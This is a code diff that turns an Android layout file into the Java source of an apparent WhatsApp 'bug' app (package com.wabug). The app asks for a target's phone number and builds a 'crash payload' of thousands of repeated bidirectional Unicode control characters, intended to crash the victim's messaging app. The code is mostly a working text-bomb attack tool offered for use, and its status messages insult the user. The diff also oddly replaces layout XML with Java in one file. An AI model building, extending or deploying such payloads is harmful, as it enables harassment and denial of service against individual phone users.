@@ -1,31 +1,46 @@
-<?xml version="1.0" encoding="utf-8"?>
-<LinearLayout xmlns:android="http://schemas.android.com/apk/res/android"
-    android:layout_width="match_parent"
-    android:layout_height="match_parent"
-    android:orientation="vertical"
-    android:padding="16dp"
-    android:gravity="center">
+package com.wabug;
 
-    <EditText
-        android:id="@+id/targetInput"
-        android:layout_width="match_parent"
-        android:layout_height="wrap_content"
-        android:hint="Nomor Target (cth: 628xxx)"
-        android:inputType="phone" />
+import android.os.Bundle;
+import android.view.View;
+import android.widget.Button;
+import android.widget.EditText;
+import android.widget.TextView;
+import androidx.appcompat.app.AppCompatActivity;
 
-    <Button
-        android:id="@+id/generateButton"
-        android:layout_width="match_parent"
-        android:layout_height="wrap_content"
-        android:text="Generate Bug"
-        android:layout_marginTop="16dp"/>
+public class MainActivity extends AppCompatActivity {
 
-    <TextView
-        android:id="@+id/resultView"
-        android:layout_width="match_parent"
-        android:layout_height="wrap_content"
-        android:text="Status: Menunggu input"
-        android:layout_marginTop="16dp"
-        android:textSize="14sp"/>
+    private EditText targetInput;
+    private TextView resultView;
+    private Button generateButton;
 
-</LinearLayout>
+    @Override
+    protected void onCreate(Bundle savedInstanceState) {
+        super.onCreate(savedInstanceState);
+        setContentView(R.layout.activity_main);
+
+        targetInput = findViewById(R.id.targetInput);
+        resultView = findViewById(R.id.resultView);
+        generateButton = findViewById(R.id.generateButton);
+
+        generateButton.setOnClickListener(new View.OnClickListener() {
+            @Override
+            public void onClick(View v) {
+                String target = targetInput.getText().toString().trim();
+                if(target.isEmpty()) {
+                    resultView.setText("Masukkan nomor target, tolol!");
+                    return;
+                }
+                String crashPayload = generateCrashPayload();
+                resultView.setText("Payload siap dikirim ke " + target + "\nUkuran: " + crashPayload.length() + " karakter");
+            }
+        });
+    }
+
+    private String generateCrashPayload() {
+        StringBuilder sb = new StringBuilder();
+        for(int i = 0; i < 5000; i++) {
+            sb.append("\u202E\u200F\u202A").append("WA_CRASH_PAYLOAD_").append(i).append("\u202C ");
+        }
+        return sb.toString();
+    }
+}
